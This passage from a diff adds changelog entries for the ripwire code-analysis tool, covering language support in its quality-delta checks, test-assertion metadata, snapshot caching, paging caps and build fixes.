Kotlin, Swift, CUDA and Metal had no local history to measure.
+
+Not read, and stated: the parameter count of a Go method (the count reads its receiver list) and of a Swift function (it reads none), so there a row is a visibility flip only; a JS `module.exports = { … }` object; a Python `__all__` built by anything but one literal list.
+
+The quality snapshot scheme moves to 44, so an older snapshot cache is rebuilt once. Gate: `test/apisurfacelangcheck.sh`.
+
+### Fixed — `--quality-delta`'s api-surface kind reads Ruby, PHP, Lua, Elixir, Dart, GDScript and Clojure too
+
+The api-surface kind now reads every code language this build parses but Protobuf, whose wire contract is field numbers and types rather than a definition's visibility or parameter count; a changed Protobuf definition stays named in `api-unread=`.
+
+The same one decision reads seven more rows of the language table: Ruby is public unless `private` or `protected` stands on the method's line or on a line of its own above it in its class (a `public` line reopens), PHP unless `private`, Lua unless `local`, Elixir `def` and `defmacro` (not `defp`, `defmacrop` or `defguardp`), Dart and GDScript unless the name starts with `_`, and Clojure `defn` (not `defn-`). Every row in these languages is `sev="minor"` until each language's precision is measured; no local history in them was available to measure, so only the gate's fixtures back these rules. The report-only legend now names the gating set (C/C++/Objective-C with CUDA and Metal, TypeScript/JavaScript, C#) instead of listing the others.
+
+Not read, and stated: a Ruby `private :name` call, and a section line inside a nested class (it also closes the outer class's later members).
+
+The quality snapshot scheme moves to 45, so an older snapshot cache is rebuilt once. Gate: `test/apisurfacelangcheck.sh`.
+
+### Fixed — source builds on AppleClang 16 (`std::formatter<InternedTextOf>` and `leafName`) (#854, thanks @asxxb)
+
+Two C++23 standard-library assumptions that compiled on Xcode 26.6 / GCC / Clang 18 failed on AppleClang 16 (macOS Command Line Tools):
+
+- `std::formatter<rw::InternedTextOf<Domain>, char>::format` (`src/infra/internedtext.h`) now templates on `FormatContext` instead of pinning `std::format_context&`, so libc++'s `std::formattable` concept check succeeds for `std::format` and `std::format_to` calls (such as `src/fordottedstring.h`).
+- `filesyms_detail::leafName` (`src/forfilesyms.h`) uses `std::string_view::find_last_of( ".:#" )` with an explicit `npos` guard instead of `std::ranges::find_last_if`, which AppleClang 16's libc++ does not ship.
+
+### Added — `ripwire <dir> --arch-init` writes the optional `.ripwire_arch_rules`, and keeps it current
+
+`--arch-init` seeds one `layer` per top-level directory (or per subdirectory, when one directory holds every file), with comment lines explaining the grammar. `--arch-init=-` prints the file without writing it. A rerun never clobbers: every existing line is kept verbatim and in order, a new directory gets one appended `layer` line, a layer that no longer matches any file is kept under a `# stale:` comment, and an unchanged layout leaves the file byte-identical. The answer says `added=`, `stale=` and `unchanged=`. A file that does not parse is refused (exit 1, with the parser's `path:line`) and left untouched. Gate: `test/archinitcheck.sh`.
+
+### Added — `asserted=1` beside `tested=1`: a test that reaches a row is not a test that checks anything
+
+- **What it says.** `tested=1` means an indexed test reaches the row over call edges, and #770's legend says that is reached, not asserted. `asserted=1` now rides beside it where at least one reaching test asserts: its own body, or a test-scoped helper it calls (over test symbols only, transitively), makes a call from its language's assertion vocabulary. An assertion in production code on the path never counts. Rahman et al. (arXiv 2610.33708, *Covered Is Not Checked*) found 18% of covered branch outcomes could change with no test failing; this is the static half of that gap.
+- **Where.** The `--callers`, `--callees` and `--impact` rows (XML, JSON `"asserted":true`, and a present-only `<asserted>` column in `--format=columnar`), CLI and MCP alike. The map's `--metrics` rows, `--pack-task` and `--for` keep `tested=` alone for now; `QMetrics::asserted` carries the column for them.
+- **Vocabulary.** One `langfacts.h` column, `assertionCalls`, one row per language: C/C++ (`assert`, GoogleTest, Catch2, Boost.Test, Unity, Check, cmocka), Python (the `assert` statement, unittest, numpy.testing, mock, pytest.raises), TypeScript/JavaScript (`expect`, node:assert, Chai), Go (`t.Errorf`/`Fatal`, testify, Gomega), Rust (`assert*!`), Java (JUnit, AssertJ, Hamcrest, Mockito `verify`), Kotlin, C# (`Assert.*`, FluentAssertions, Moq), Ruby (minitest; RSpec `expect` in a named helper), Elixir (ExUnit), Lua (`assert`, luaunit), GDScript (GUT) and Clojure (`is`/`are`), each with a gate control. Scoped out: Bash (a shell test checks exit codes, and its reach is subprocess-driven, outside the graph), Dart (package:test registers every test as an anonymous callback inside the named function `main`, so counting it would over-claim), and Swift, Objective-C and PHP (on XCTest and PHPUnit fixtures `tested=` itself never fires, so no control can hold).
+- **Honesty.** Absence means none found, never none exists: the match is by name, like every call edge, and an assertion call in a reaching test is not proof it checks that row. An anonymous test callback (Jest/Vitest/Mocha, RSpec `it`, busted `it`, clojure.test `deftest`) has no symbol of its own: its calls belong to the file's module scope, which stands in for every example in the file. Its assertions are therefore never counted (counting them would over-claim); a named test function in those languages still counts.
+- **Cache.** `queries/python/tags.scm` now records the `assert` statement as a call named `assert`, so the ingest cache version moves to 57 (above main's 55).
+- **The served QMetrics record (#756).** The record (version 2) now stores `asserted` beside `tested`. It refuses a stored asserted row that is not a tested row. Its key gains an `asserts` component (every Call/Macro site of a test symbol, by its bytes) and the in-edge CSR. An assertion call is usually external, so adding one moves no edge; without that component a served record would hand out a stale `asserted=`. `RIPWIRE_STATS=1`'s `[verbfs] qmetrics` line also says `asserted=N`.
+
+Gates: `test/assertedcheck.sh`, and `test/qmetricscheck.sh` I7 (with its NOASSERTS mutant).
+
+### Changed — the MCP server's `at=` stamp comes from the STAMP record too
+
+`gitstamp::stampAt` asks git three questions per answer: `rev-parse --verify HEAD`, `status --porcelain` and `rev-parse --is-shallow-repository`. Two of them are exactly what the STAMP record holds, and a served warm CLI `--for` has asked neither since #752. The record was armed only for a one-shot CLI `--for`, so the MCP server — the surface an agent calls — paid all three children on every request, inline on the request thread. Measured on main 03cbe7115, three `for` calls in one stdio server over libzmq: 3 `rev-parse --verify HEAD`, 3 `rev-parse --is-shallow-repository`, 3 `status --porcelain`. The record is now armed once per `tools/call` over a single git root, so the first request records and every later one serves those two answers from files.
+
+The stamp stays live. Arming is PER REQUEST, and `arm()` re-reads every file the stored answers depend on, so a commit between two requests of one session moves `at=`. The `+dirty` bit is still never stored (`gitstampstore.h`): `status --porcelain` runs on every request, as before, because the record keys only files in the git directory and the environment and an unstaged edit or a new untracked file changes none of them.
+
+Gate: `test/mcpstampcheck.sh` counts git children through `GIT_TRACE2_EVENT` across six `for` calls in one FIFO-driven server, with a commit and an untracked file staged between them, and carries a mutation control (a record served without re-reading its dependencies must break the liveness arm).
+
+### Added — `--quality-delta` names a test arm whose PASS line can print FAIL (`defect="borrowed-verdict"`)
+
+A ninth defect-shape facet, report-only (`sev="minor"`, never gating).
+
+`borrowed-verdict` covers Bash test scripts. It names a verdict reported through `cmd && ok "…" || no "…"` on ONE physical line. `||` binds to the whole `&&` chain, so the FAIL reporter fires when the PASS reporter *itself* returns non-zero — not only when the condition failed. A failed write of the PASS line (a closed stdout, a full disk, a `printf` that cannot reach its pipe) then prints FAIL for an arm that passed, in that arm's own words. The fix is either a reporter with a contract it cannot break (`…; return 0`, so the `||` can only read the condition) or an if/else arm. Report-only because whether a given chain misreports depends on that reporter's return contract, which this check does not read.
+
+`test/gateexitcheck.sh` arm (G2) owns the shape and this takes its definition verbatim: one physical line, the `&& <PASS reporter>` before the `|| <FAIL reporter>`, heredoc bodies and `$( )` read as data. The same chain spelled across backslash-continued lines is the identical construct and is deliberately not a row, as in that gate. The two reporter names are the one generalization — G2 greps the literal words this suite uses, the facet asks the reporter classifier the sibling Bash facets already share, so `report_pass`/`report_fail` is covered too. The point of the facet is the timing: G2 is a gate, so an author learns about the arm after a full CI build, while `--quality-delta` is the "am I done" checkpoint at the author's desk, and it is delta-scoped, so instances already on a branch stay visible without blocking.
+
+The quality snapshot scheme moves to 42, so an older snapshot cache is rebuilt once: a site value's facet now takes four low bits rather than three. The retired three-bit spelling joins the two-bit one in the ack-key migration, so a released defect-shape ack re-files to its current key instead of re-reporting.
+
+### Fixed — the warm snapshot is keyed on `--ignore-tests` and on the build that wrote it
+
+Two inputs could reach a stored graph without being in the snapshot's key. Neither was seen to change an answer; both are closed because a stale snapshot is a wrong answer at exit 0. (1) `--ignore-tests` drops the test files' symbols, references and bindings between the stored model and the graph, and the graph section's guard is three counts. A test file that adds bindings only (`let x: Foo;`, `export default helper;`, `using namespace std;`, `extern int counter;`) left the three counts equal, so a graph resolved under one view was served to the other. The flag is now part of the options key, so each view keeps its own snapshot and a caller that alternates no longer rewrites one file every run. The flagless key is unchanged. (2) A dev build and a Release build of one source tree shared a producer identity and served each other's snapshot, which stores floats (ranks, prior weights, in-edge weights) that the two builds compute under `-ffast-math` with different inlining and LTO. The snapshot header's build field now also carries a build key: a digest of the compiler and its version, the target, the build type, LTO, PGO and every compile and link flag. A snapshot that another build wrote is refused (`why=producer` under `RIPWIRE_SNAPSHOT_STATS=1`), and the run walks, decodes and resolves as it would with no snapshot. Measured on 8 repositories, a dev build and a Release build of one commit gave equal answers and equal stored graphs: there was no observed difference, but nothing promises one. Answers without `--ignore-tests` are byte-identical. `test/warmsnapcheck.sh` gains arms KA0-KA5 and KB (KB runs when `RIPWIRE_BIN_OTHER` names the other build type).
+
+### Changed — one parse cache blob serves every verb (ONE-PARSE, #729)
+
+The warm-by-default parse cache kept two blobs per tree, one per verb class (`ripwire-<key>-lean-c…` for the map and the navigation verbs, `ripwire-<key>-rich-c…` for `--for`, `--exemplar`, `--metrics`, `--uses`), so a `--for` straight after a map parsed the whole tree again. Since cache format 56 every record is the rich one, whichever verb wrote it; a lean verb drops the rich-only rows (value-use references and def subtoken stats) after reading, so both classes share one blob, `ripwire-<key>-c56p<parser>.bin`. `test/cachesplitcheck.sh` holds that the lean model built from the shared blob has every fact family the size a lean parse gives it, and that map, `--deps`, `--callers`, `--expand` and `--for` answer byte-identically to `--no-cache` after either order. `--index-out=BASE` now parses once and writes the same blob under both of its names. The first run after upgrading parses once; old `-lean-`/`-rich-` blobs are evicted as another build's.
+
+### Changed — the warm snapshot is recorded by the run that parses (RECORD-FIRST, #729)
+
+The warm snapshot (`ripwire-warmsnap-…bin`) used to be written only by a run that re-extracted nothing, so after every edit, and after the first run on a tree, two calls parsed before a third was served from the snapshot. Since snapshot format 10 a run that parsed records the snapshot too, so the next call is served. The file has a header with a table of three sections (TREE, MODEL, GRAPH) at 16 KiB boundaries; each section has its own digest and is checked only when a run reads it. The file is memory-mapped, and the writer streams the model and graph sections to disk as they are built instead of holding a second copy in memory. Inside the 2-second window after an edit, only the TREE section is held back, so the next call loads the graph and builds the model. `RIPWIRE_NO_RECORD_FIRST=1` restores the old rule. `test/recordfirstcheck.sh` checks that calls 1, 2 and 3 give the same answer for the map and `--for` in either order, with and without the snapshot, and that each invalidation reports its `why=`.
+
+### Added — `--callees` names the calls the resolver left unbound and undeclined (`<unres>`)
+
+A call whose name is defined in the tree but that kept no edge and no decline record was silent on `--callees`: no row, no `<dc>`, only the corpus-wide `graph_unresolved=` gauge counted it. Two resolver outcomes had that shape: every in-tree definition of the name was filtered out (another language's only, a known-indirect call, a local or closure, a refused ES import), and a Rust call whose written qualifier ruled every in-tree definition out on a path not provably outside the tree (a `pub use` re-export the scope guard does not read). Measured on 61 callee cells over zed, nushell, cockroach, terraform, envoy, cpython, vscode and jq, these were cpython's `PyErr_Occurred` (its C definition is not extracted, so only a Python test definition is in reach) and zed's `language_model::read_credentials`. buildGraph now records each such call (`Graph::unresolvedSites`, kept in the warm snapshot, 8 B per call), and the callees answer names the called names once, first call first, on one `<unres n= calls= more=>` line after `<stdm>` (at most 8 names; `more=` counts the rest). It is not an edge: no `count=`, row or `hop_tested=` moves. `--json` and the MCP `find_symbol` twin carry `"unres"`; the columnar form carries neither, as with `<stdm>`. New gate `test/unrescalleescheck.sh`.
+
+Versions: warmsnap `kVersion` 14 (the GRAPH section carries the records).
+
+### Changed — `--callers` binds the source copy of a two-copy method and names the copy
+
+`--callers=Owner.method` used to refuse when the name had two bodied definitions and one of them was a copy, such as vscode's `extensions/copilot/src/util/vs/…` tree, whose files open with "DO NOT modify, this file was COPIED". Now, when every definition left after the test-path and bodyless ones are dropped is a copy except ONE, the source one answers. A copy is a file under a CI or tool dot directory, a vendoring directory or the demo/generated tier, or a file whose head declares it generated or copied. The root carries `narrowed=` as before, plus `copy_p=` (each copy as `p:line`) and `copy_next=` (the callers call on the first copy). MCP `find_referencing_symbols` and the `callers` batch verb answer the same copy (`copy_p` / `copy_next` / `copy_note`). Two source definitions, or none, still refuse. `--for` is unchanged. New arms (d6)-(d9) and (e4) in `test/gvassemblycheck.sh`.
+
+Versions: the session legend dictionary moves to `dictv=0d983acad983c50f entries=1322` (the `copy_p=` and `copy_next=` entries); docs/COMMANDS.md and the 2026-11-23 showcase capture record the new pair.
+
+### Changed — `--quality-delta` says which changed languages defect-shape did not read, and takes `--quality-kinds` on the working tree
+
+A clean `--quality-delta` answer on a TypeScript, Go, Rust or Java change used to read as "defect-shape checked it": the kind's "not checked" sentences print only beside one of its rows. The root now carries `unscanned_langs=` (also in `--json` and the MCP `quality_delta` tool), listing the languages of the change's code files that defect-shape has no scanner for; it scans C, C++, Python, Bash and Markdown. The attribute is absent when every changed code file was scanned, so an answer on a C, C++, Python or Bash change is byte-identical to before.
+
+`--quality-kinds=K[,K]` now runs on the bare (working-tree) `--quality-delta` as well as the range form; a call without it is unchanged.
+
+Text fixes: the `--lint` help names `c-style-cast` (it said `c-cast`, which is no rule); the `.ripwire_config` unrecognized-key message and legend name both keys the file reads, `register_macros` and `vendored_paths`; `--quality-baseline` and the MCP `quality_baseline` tool say they snapshot every kind; `--naming-locals` says it reads C/C++ locals; the defect-shape legend names the C printf family among the formats format-arity does not check.
+
+### Changed — CI: `binoverridecheck` and `mcpframehonestycheck` never share a shard, and `binoverridecheck` dispatches longest-first
+
+Both gates ran at their 1200 s budget on the macos-26 Release leg's shard 2/4 (1,137.4 s and 1,106.2 s on #754's run; 1,207.8 s and 1,201.3 s, killed, on #756's) and failed at random on unrelated PRs. The cost-balanced slicer put them in the same shard on every leg. On the macos-26 plain leg, whose skip list drops `binoverridecheck`, `mcpframehonestycheck` finished in under 262 s.
+
+- `test/pargates.py` has a declared anti-affinity table, `SHARD_APART`. The slicer never hands a gate a shard that already holds another member of its group, as long as there are at least as many shards as members. The pair is the table's only group. `--shard-plan` now lists each shard's gates, as its comment always said it did.
+- `test/binoverridecheck.sh` runs its sub-gates longest-first, using `.github/binoverride-weights.json` (869 rows: the larger of two timed local runs, staged and unstaged, 2026-11-26). A gate with no row runs first, as unknown. Its output and verdicts are unchanged. Replayed against the measured durations, the 6-worker wall drops from 313.7 s to 276.5 s on the staged run (the CI shape) and from 333.4 s to 303.4 s on the unstaged one.
+- New gate `test/shardapartcheck.sh`. It reads the shard counts and skip lists from the workflow and checks that, for each of them and for N = 2..8, the real slicer's plan partitions the gate list and the pair lands in different shards. A synthetic root with the table emptied puts the pair in one shard, which shows the check can see a collision.
+
+### Changed — a `--for` page 1 that answers a lookup is capped at 7,000 B
+
+Page 1 of a paged default `--for` answer was capped at the page it served without a cap (SIZE-PAGE), a median of about 14 KB. Now
+(CLASS-BUDGET, `src/forpagebudgetswitch.h`, `src/lookupgate.h`, `src/forpages.h`, `src/verbs_for.h`) the cap is set by the question.
+A terminal lookup about a subject the question names — where a name is defined, who calls it, where a quoted text is raised, what is
+never called — gets 7,000 B (dev-130, fired and graded: every item kept, page-1 bytes -50.8 %). Every other question keeps the
+SIZE-PAGE cap: an exploratory cap (10,000 or 11,000 B) still moved graded items off page 1, so exploratory questions are not capped yet. The class is read from the question's words alone
+(`src/lookupgate.h` `lookupClass`: the where-defined cue rule plus the question's subject), so each next= page re-derives it. The
+cap counts every byte page 1 serves: root, rows (as lines), legend and the question-sites block. `budget_bytes=` states it.
+
+A page over its cap degrades in a fixed order, each step only while it is still over: the core legend becomes the pointer to the
+full legend (`--legend=last`), the bodies become pointer rows (`--bodies=pointer`'s form), then rows move from the end of page 1
+to page 2. Before that cut, a who-calls question leads with its small callers block (one definition, at most 8 callers;
+`src/foranswerfirst.h` `leadSmallSubjectCallers`), so the cut takes ranked rows and not the answer (dev-130 ld-cockroach-08 kept its
+four callers). The report-only `subject=` attributes are added only while page 1 stays within its class cap. Page 1 never holds a row the uncapped page 1 did not, and every row it drops is on page 2 by the root's next=. A page that
+fits its cap is the uncapped page. `RIPWIRE_CLASS_BUDGET=0` restores the SIZE-PAGE cap (byte for byte the answer before this
+change). `RIPWIRE_PAGE_BUDGET=0` turns both off, and its measurement arms keep their meaning. `--version` names
+`classbudget=on|off`. A spelled `--legend`, another `--page-bytes` size and MCP are unchanged. New gate `test/classbudgetcheck.sh`.
+
+### Fixed — the CLI `--batch` pages under the output ceiling by whole sub-answers
+
+Each sub-verb bounds its own answer, but a batch of many did not, so `ripwire . --batch=FILE` could print far past the 30,000 characters Claude Code shows inline. The harness then saved it to a file and showed a 2,000-character preview. The MCP `batch` verb pages the same unit (#774).
+
+- A batch whose answer fits is unchanged, byte for byte.
+- Past the 24,000-byte output ceiling, the answer is served in pages of whole `<q>` sub-answers. The root says `offset= shown= has_more=` and, when more follow, `next_offset=` and `next="--batch=FILE --offset=K"`. The `next=` also replays the flags that shaped the sub-answers (`--legend=`, `--top-k=`, `--order=stable`, `--no-redact` and the crawl scope).
+- A sub-answer is never split. One larger than a page by itself is served alone and whole: `over_ceiling="1"` on the root, plus one stderr line naming its size.
+- `--page-bytes=0` prints the whole batch, with the same over-ceiling stderr line `--for --page-bytes=0` prints. `--page-bytes=N` with N > 0, `--page-bytes=0 --offset=K`, an `--offset` past the last sub-answer and `--limit` all refuse.
+
+Gate: `test/outputceilingcheck.sh` arms B0–B18 and N-B.
+
+### Changed — `--graph-query` and `--grep a|b` errors name the command that works
+
+Two error shapes seen in agent sessions now answer or name a fix. A refused `--graph-query` prints its nearest valid form, but only when that form evaluates cleanly against the graph, plus one working example. A literal `--grep` pattern that holds a bare `|` and matches nothing as a literal is answered by its regex reading, marked `literal_hits="0"`; that answer never claims `complete=`, and if the regex engine gives up on a file during that reading the verb refuses it as any `--regex` does (the file named on stderr, exit 1, no answer). Every other successful invocation prints the same bytes as before: a `--graph-query` the parser accepts, and a `--grep` outside that fallback (no bare `|`, a literal hit, `--regex`, or a literal scan that could not read every indexed file). (A missing `<dir>`, the third shape, is handled by the S5 DIR-DEFAULT change.)
+
+### Fixed — Clojure: the call that is the whole body of `#(f %)` is recorded (#548, thanks @IG-ABHINAV)
+
+An anonymous function literal reads as `(fn* [x] (f x))`, but its own head was never extracted as a call, so `(map #(cube %) xs)` left `cube` without that caller in `--callers`, `--callees`, `--impact` and `--uses`. A call nested inside the literal (`#(+ (square %1) %2)`) already worked, which hid the gap. The head is now a call, also under metadata (`^:once #(cube %)`). A quoted literal stays inert, a special-form head (`#(if % 1 2)`, `#(doto %)`) records nothing, and a parameter head (`#(%)`, `#(%1 %2)`) is never resolved to a definition. New arm 2 in `test/clojurecheck.sh`. On the fixtures only the outputs that name the two new callers of `cube` move (the map, `--tree`, and `--callers`, `--impact`, `--uses` of `cube`); the medley clone (weavejester/medley) is byte-identical.
+
+Versions: `kParserVer` 354 -> 358 (rich file tag 359; set at the rebase-land, the branch carried 344).
+
+### Fixed — `--clones` says that a group can span languages
+
+The candidate pass filters on symbol kind alone and carries no language term, so a clone group can
+span languages — and does, in 3 of 262,737 groups measured over five polyglot corpora. The document
+never said so: the row prints no language, the legend had no language clause, and `docs/COMMANDS.md`
+had no caveats block, so a reader meeting a `.cc`/`.rs` group had to infer the crossing from file
+extensions. Two neighbouring verbs already carry the house template for exactly this (`--biggest-first`
+"so V is cross-language", `--nonlocal-state` "that absence is NOT a measured zero").
+
+Now disclosed in three places, split by what each costs: the per-document legend carries only the
+fact (a group can span languages, none is printed, read `p=`), while `--help` and COMMANDS.md carry
+the interpretation — a crossing is only meaningful where a link unit, a classpath or a declared
+FFI/ABI surface already binds the two sides, and absent one, two bodies that rhyme is a coincidence.
+Prose only; no new attribute, and no change to clone detection.
+
+### Documented — a time-ordered backtest of the co-change partners against two baselines
+
+`bench/cochange/` replays real commits to ask how often `--situ`'s co-change partners name a file that the same commit also touched, once that file is held out. It compares them against same-directory files and an independent Python co-commit count. Each arm sees only history reachable from the commit's first parent, inside the same 18-month window anchored on the parent. The protocol was stated in the README before the first run. An external incomplete-change dataset (arXiv:2609.34317) was checked first and publishes no artifact. `test/cochangebacktestcheck.sh` builds a git fixture with a known answer. It proves that the harness scores Hit@k correctly, and that a coupling which exists only after the commit is never found, while a deliberate `--leak-future` mode does find it.
+
+### Changed — a one-file co-change question fills its list with corroborated 2-commit partners (`floor_tail="corroborated"`)
+
+With one seed file (`--cochange=FILE`, a one-file `--situ`, a one-seed `--pack-task` `<partners>`, and their MCP twins), the support floor of 3 shared commits often left nothing to show: across 200 sampled commits of kubernetes, 73 one-file questions got no partner. Dropping the floor to 2 found more of the files that really changed together, but it also listed noise. So the floor stays 3, and the list is now filled up to 10 with 2-commit partners that something else corroborates. A partner qualifies when it moved in at least half of the seed's commits, or when the code links the two files: an include or import edge either way, a call edge either way, a test-of pair, or the same directory of 20 indexed files or fewer. These rows always rank below every 3-commit partner and never displace one. Each row says why it is listed (`why=support|confidence|link`), and the answer carries `floor_tail="corroborated"`. A question with several seed files is unchanged.
+
+Backtest (`bench/cochange` protocol, seed 1126, one file of a real commit as the only seed), Hit@10 at floor 3 → with the tail: ripwire 0.505 → 0.555, kubernetes 0.500 → 0.615, django 0.270 → 0.360, fastify 0.458 → 0.510. The share of listed partners that really changed in the commit went from 0.156 to 0.160, 0.240 to 0.231, 0.182 to 0.178 and 0.205 to 0.201. All three conditions of the rule recorded before the run hold. New gate `test/cochangetailcheck.sh`.
+
+### Changed — every co-change partner list says its support floor, and every `--situ` partner row its shared-commit count
+
+`--situ`'s `[3]` section printed each partner as a percentage alone ("co-edited in 67% of commits"), which cannot tell 2 of 3 commits from 200 of 300. No co-change answer named the floor a partner had to reach, which is the reason a partner with fewer shared commits is missing. The co-change backtest (`bench/cochange`) found that this floor decides most of what a one-file question can answer. Every `[3]` row now ends `, together=N`, and the MCP `situational_awareness` `forgotten` rows carry `"together"`. The floor is stated wherever partners are listed: `floor="3"` on `--situ`'s `[3]` header, on `<cochange>` for `--cochange=FILE`, and on `--pack-task`'s `<partners>`. The JSON twins carry it as `cochange_floor`, `floor` and `partners_floor`, and both legends define it. No row moves: the lists are byte-identical apart from these attributes. New gate `test/cochangefloorcheck.sh`.
+
+### Fixed — the default `--for` page 1 keeps its data notes: `--adaptive`'s cut, the doc-mention surfacing and the relevance floor are disclosed again
+
+θ5 (0.7.0) gave the defaulted CLI `--for` page 1 a *core* legend: the first (schema) comment of the document legend, cut at a `"; "` clause boundary to fit 1 KiB including a pointer to the full legend (`--legend=last`), with the freed bytes handed to rows. The cut is a cut of **definitions**, and a definition survives it because the pointer names the call that prints the same bytes in every answer.
+
+The note channels are not definitions. `" [adaptive: kept 7 of 40 - cliff at rank 7, 61% drop]"`, `" [doc mentions: 2 docs, 1 symbol; doc_mentions=]"` and `" [floor: kept 7 of 40]"` are **this answer's data** — the cliff rank, the drop, what the surfacing found. They are appended last, so they sat in the comment's final bytes and were the first thing the 1 KiB cut threw away. This repo's own `--for="tree-sitter parse of a source file" --adaptive` carried a 1,661 B schema comment whose last 220 B were exactly those two notes: the defaulted posture disclosed no narrowing at all, while `--legend=compact`, `=full`, `=last` and `RIPWIRE_NO_CORE_LEGEND=1` each carried it. Following the pointer does not recover a datum the way it recovers a definition — it re-runs the query and re-derives it.
+
+It also silently undid `SHOWCASE-TAIL-SEAM` (2026-11-20), a fix made so that very `[adaptive: kept N of N]` clause would reach the page. `showcasecapturecheck` arm (G) is what caught it, four days later, as a caption claiming a clause its block no longer held.
+
+The notes are now held back from the clause cut and appended after the pointer, **charged to the same 1 KiB**: they displace definition clauses rather than widening the core, so page-1 bytes are unchanged and `corelegendcheck` (C1)'s bounds are untouched. On this repo the `--adaptive` schema comment is 1,002 B with both notes and the pointer. A group counts as a note only if it is `" ["` … `"]"` holding no further `]` and carrying a `": "` label seam — the shape every emitter writes; prose that merely ends in a bracket stays in the cuttable body.
+
+Gate: `corelegendcheck` arm **(C10)** — every note the full `--legend=last` page 1 carries is in the core schema comment too, on the default fixture (one note) and on an `--adaptive` fixture (two notes back to back, so the multi-note walk is exercised), and that comment still meets (C1)'s bounds. It counts the notes it read and fails on zero, so it cannot pass vacuously. **(C10n)** is the negative control: the same comparison against a core page with its note tail stripped must fail. Both arms are red on a pre-fix binary and green after, with no other arm moving.
+
+Also in the showcase capture: `--rank-by=churn --include-bots` is now recorded beside its churn sibling. It was the one flag of 195 that `showcasecapturecheck` arm (D) found neither captured nor listed in the "Not run (and why)" sentence — the committed capture's not-run entry for it answered to no recipe. Both arms matter to the same reader, and both re-record the same document, so they land together: (D) 195/195, (G) 2 header-clause claims checked and fulfilled.
+
+One path appended a **definition** clause where the notes end, which broke the premise the walk above rests on. `appendCompactForLegend` wrote `extraNotes` after the note channels, and its only value — `kForDegradedBundleNote`, the `reason=degraded` clause served when the signature block could not be measured — ends in prose. The tail then read `… [adaptive: kept 5 of 40 …] [floor: kept 0 of 5]; reason=degraded: … est_tokens is omitted`, the backward walk stopped on the first character that was not `]`, and the whole note run fell inside the cut again. That clause is a definition, so it now rides with the other `"; "` clauses and the data notes are last on every path; the comment is the same 877 B on the fixture that found it, since nothing was added. Gate: `corelegendcheck` **(C11)** runs the walk over a degraded header (`RIPWIRE_FAULT_CHARGE_BUFFER=1`, the switch `forautobodycheck` #11 uses; it is compiled out under NDEBUG, where the arm SKIPs rather than passes blind) and requires every note back; **(C11n)** requires the same walk to recover none once that clause sits behind the notes. (C11) is red on a pre-lane binary — 0 B of tail, both notes lost — and green after.
+
+The loss was **latent, not shipped**: with that fault injected the degraded answer is served unpaged, so `coreSchema` never ran on it (measured over three queries × two `--page-bytes` on this repo and three on the fixture). The premise was broken, the output was not. One gap of the same shape is left open and named rather than guessed at: the DEFAULT (non-compact) dialect writes its data notes early, with five definition clauses after them, so the walk would find nothing there either — but every `bundle="auto"` answer reachable on this repo is unpaged with a sub-1 KiB legend (293 B, 937 B), so no loss can be demonstrated and no fix is made on a guess.
+
+### Fixed — `counts_snapshot.py` no longer tells a feature PR to refresh the counts snapshot
+
+Both of its staleness messages pointed a reader the wrong way, and one of them said so explicitly. The bounded message — the one `test/gendocsmergecheck.sh` arm (D) prints when a total drifts past `MAX_DRIFT` — ended *"run: python3 docs/counts_snapshot.py refresh (in this PR; a refresh conflicts with no feature PR)"*, and the unbounded one named the refresh with no qualifier at all. `docs/counts.tsv`'s own header says the opposite: *"A feature PR leaves it alone, which is what keeps two open changes that each add a gate or a cap from conflicting on a total."*
+
+**The header is right, and it is measurable.** Refreshing in two independent worktrees of different branches gives `gates.scripts` **959 vs 958**, `limits.caps` **493 vs 492**, `limits.constants` 503 vs 502, `limits.files` 170 vs 169 — because each refresh counts the tree it runs in. So two feature PRs that both follow the hint produce *different* totals, git merges them cleanly with no conflict to warn anyone, and the published number becomes whichever landed last, counting only its own additions. A refresh is conflict-free in the git sense and wrong in the arithmetic sense, which is exactly the kind of advice a message should not give.
+
+Both messages now say a **maintainer** refreshes it on a tree that **is** main, in a PR of its own, and that a feature PR leaves the file alone and stays red here until that refresh lands. The bounded one carries the measurement, so the next reader does not have to re-derive it.
+
+This cost real time on 2026-11-29: the bound for `gates.scripts` is 10 and main sat at exactly 10 (snapshot 948, live 958), so the first lane to add any `test/*.sh` reached 11 and went red through no fault of its own. Four lanes hit it at once. Two of them followed the hint and refreshed, which is how the disagreement surfaced; the fix was one maintainer PR, and this message is what should have sent them there.
+
+No behaviour changes: `check`, `check --max-drift`, `show` and `refresh` keep their exit codes, and both corrected paths were exercised by forcing a drift of 58 in a scratch copy of `docs/counts.tsv` and reading what each one printed. `gendocsmergecheck`, `gatecountcheck` and `limitstablecheck` all ALL PASS.
+
+### Added — `--quality-delta` names a test arm that passes on an empty answer (`defect="zero-evidence"`) and a wrong count word (`defect="count-drift"`)
+
+Two new defect-shape facets, both report-only (`sev="minor"`, never gating).
+
+- `zero-evidence` covers Bash test scripts. It names an arm that passes when every run it reads exits 0 and prints nothing, such as an absence grep or a `cmp` of two answers, when no twin arm can fail on that empty answer. A twin is another arm that reads the same run, the file its output went to, or a variable captured or derived from it, and that can fail on the empty answer. A checked exit status does not help, because a broken verb that exits 0 with an empty page passes it. An arm whose claim is emptiness (`[ -z ]`, `[ ! -s ]`) is not a site. Neither is a statement a vacuous-assert shape already names.
+- `count-drift` covers Markdown and C/C++ string literals. It names a count word that introduces a list of names ("the twelve kinds: ...", "six facets (a, b, ...)") when the count is wrong. Either the list holds another number of names, or every name is in one of the tree's string-literal name arrays and that array holds another number. `why=` says which, and names the members the list leaves out. So a kind added to a name table gives a row on every doc and help string whose count word introduces a list of that table's names and still counts the old set. A count with no list after it ("there are thirteen kinds") is not checked.
+
+Measured in docs/EVALS.md (CR-QD-3). The quality snapshot scheme moves to 41, so an older snapshot cache is rebuilt once. Markdown files now leave a defect-shape presence record.
+
+### Fixed — `--edit-check` reads a C++ default that spells a template argument list, and a `...` that is not the list's tail; a cut `--pack-task` head says how many rows it prints
+
+Three findings CodeRabbit left on #856, each red on the merged main first:
+
+- `--edit-check` split `int take( int x, Pair<int, int> p = Pair<int, int>{} )` into three parameters, so the list read as `arity_unknown="1"` and no caller was checked. A default value's `<` after a name, closed by a balanced `>` that a template-id continues past (`{`, `(`, `::`, `,`, `)`), now holds its commas. A comparison (`bool b = 1 < 2`) still splits. A comma inside angles that hold any other byte (`IP<-1, 2>{}`) still splits, and the list stays `arity_unknown=`, disclosed.
